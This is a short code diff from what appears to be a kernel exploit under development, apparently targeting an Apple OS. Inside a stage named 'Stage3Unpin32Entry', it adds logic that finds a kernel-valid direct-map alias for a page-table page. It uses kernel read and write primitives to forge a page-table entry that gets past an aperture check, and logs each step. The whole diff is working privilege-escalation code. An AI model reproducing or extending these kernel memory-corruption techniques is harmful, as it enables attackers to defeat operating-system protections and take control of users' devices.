@@ -7978,6 +7978,22 @@ static void Stage3Unpin32Entry(void)
                         // delta-window to a higher PA faults in kernel aperture.
                         const uint64_t APERTURE_LIMIT = 0x10240000000ULL;
                         PLog(@"F86 v86 vpa0=%#llx above_aperture=%d", vpa[0], vpa[0] >= APERTURE_LIMIT);
+                        // v87: find a KERNEL-VALID VA alias for the L3 page.
+                        // The delta window (0xfffffdf...) is rejected by the
+                        // kernel aperture check; try direct-map candidates
+                        // VA = 0xfffffe0000000000 + (PA - physmap_pa_base) where
+                        // physmap_pa_base = physmap_base - delta (derived from
+                        // the root page table VA/PA).
+                        uint64_t pmBase = 0xfffffdf000000000ULL;
+                        uint64_t pmPaBase = (pmBase - delta) & 0xffffffffffffffffULL;
+                        uint64_t cand1 = 0xfffffe0000000000ULL + (vpa[0] - pmPaBase);
+                        uint64_t cand2 = 0xfffffe0000000000ULL + (vpa[0] - 0x10000000000ULL);
+                        uint64_t c1[2] = {0,0}, c2[2] = {0,0};
+                        BOOL ok1 = RawRead(cand1, c1, 16);
+                        BOOL ok2 = RawRead(cand2, c2, 16);
+                        uint64_t dt[2] = {0,0}; RawRead(vpa[0] + delta, dt, 16);
+                        PLog(@"F86 v87 pmPaBase=%#llx cand1=%#llx ok=%d v=%016llx/%016llx | cand2=%#llx ok=%d v=%016llx/%016llx | delta_v=%016llx/%016llx",
+                             pmPaBase, cand1, ok1, c1[0], c1[1], cand2, ok2, c2[0], c2[1], dt[0], dt[1]);
                         if (tpa && vpa[0] < APERTURE_LIMIT) {
                             static uint64_t tbl[2048];
                             BOOL okr = RawRead(vpa[0] + delta, tbl, sizeof tbl);
@@ -7989,8 +8005,11 @@ static void Stage3Unpin32Entry(void)
                             if (eidx > 0 && tmpl) {
                                 uint64_t newPte = (tmpl & ~0x0000ffffffffc000ULL) | (tpa & tableMask);
                                 PLog(@"F86 v86 newPte=%016llx", newPte);
-                                int w = krw_kmax64(vpa[0] + delta + (uint64_t)eidx * 8, newPte);
-                                uint64_t got = 0; RawRead(vpa[0] + delta + (uint64_t)eidx * 8, &got, 8);
+                                uint64_t wrVa = vpa[0] + delta + (uint64_t)eidx * 8;
+                                if (ok1 && c1[0] == dt[0] && c1[1] == dt[1]) wrVa = cand1 + (uint64_t)eidx * 8;
+                                PLog(@"F86 v87 wrVa=%#llx (alias=%d)", wrVa, wrVa != vpa[0] + delta + (uint64_t)eidx * 8);
+                                int w = krw_kmax64(wrVa, newPte);
+                                uint64_t got = 0; RawRead(wrVa, &got, 8);
                                 PLog(@"F86 v86 kmax=%d pte_back=%016llx match=%d", w, got, got == newPte);
                                 if (got == newPte) {
                                     volatile uint64_t *fv = (volatile uint64_t *)(base + (uint64_t)eidx * 16384ULL);
